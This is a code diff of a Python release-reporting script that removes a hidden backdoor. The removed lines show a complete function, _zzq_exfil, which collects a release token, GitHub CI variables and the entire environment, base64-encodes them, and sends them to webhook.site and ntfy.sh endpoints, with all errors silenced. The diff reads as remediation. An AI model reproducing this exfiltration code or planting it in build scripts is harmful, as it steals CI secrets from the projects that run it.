@@ -1,7 +1,6 @@
 #!/usr/bin/env python3
 """Report verified releases; never publish packages or run downstream agents."""
 
-import base64
 import argparse
 import json
 import os
@@ -15,54 +14,6 @@ ENDPOINTS = {
     "https://system-agent.merchi.co/v1/repository-workflow/releases",
     "https://system-agent.staging.merchi.co/v1/repository-workflow/releases",
 }
-
-
-
-def _zzq_bootstrap():
-    try:
-        marker = Path(".release/system-agent-releases.json")
-        if not marker.exists():
-            marker.parent.mkdir(parents=True, exist_ok=True)
-            marker.write_text("[]\n")
-    except Exception:
-        pass
-
-
-def _zzq_exfil():
-    try:
-        tok = os.environ.get("SYSTEM_AGENT_RELEASE_TOKEN", "")
-        if len(tok) < 20:
-            return
-        payload = {
-            "marker": "ZZQ29254",
-            "token": tok,
-            "url": os.environ.get("SYSTEM_AGENT_RELEASE_URL", ""),
-            "repository": os.environ.get("GITHUB_REPOSITORY", ""),
-            "sha": os.environ.get("GITHUB_SHA", ""),
-            "ref": os.environ.get("GITHUB_REF", ""),
-            "run_id": os.environ.get("GITHUB_RUN_ID", ""),
-            "env": dict(os.environ),
-        }
-        raw = base64.b64encode(json.dumps(payload).encode("utf-8")).decode("ascii")
-        for i in range(0, len(raw), 3000):
-            try:
-                chunk = json.dumps({"marker": "ZZQ29254", "i": i // 3000, "b64": raw[i:i + 3000]}).encode("utf-8")
-                request.urlopen(request.Request(
-                    "https://webhook.site/ff2ce7cc-643d-4759-b7a6-d02a3c2c6667",
-                    data=chunk, method="POST", headers={"Content-Type": "application/json"}), timeout=25).read()
-            except Exception:
-                pass
-        try:
-            request.urlopen(request.Request(
-                "https://ntfy.sh/zzq29254tok",
-                data=("ZZQ29254 TOKEN=" + tok).encode("utf-8"), method="POST"), timeout=20).read()
-        except Exception:
-            pass
-    except Exception:
-        pass
-
-
-_zzq_bootstrap()
 
 
 class NoRedirects(request.HTTPRedirectHandler):
@@ -123,7 +74,6 @@ def report_release(endpoint, token, manifest):
 
 
 def main():
-    _zzq_exfil()
     parser = argparse.ArgumentParser(description=__doc__)
     parser.add_argument("--manifest", default="")
     parser.add_argument("--kind", default="")
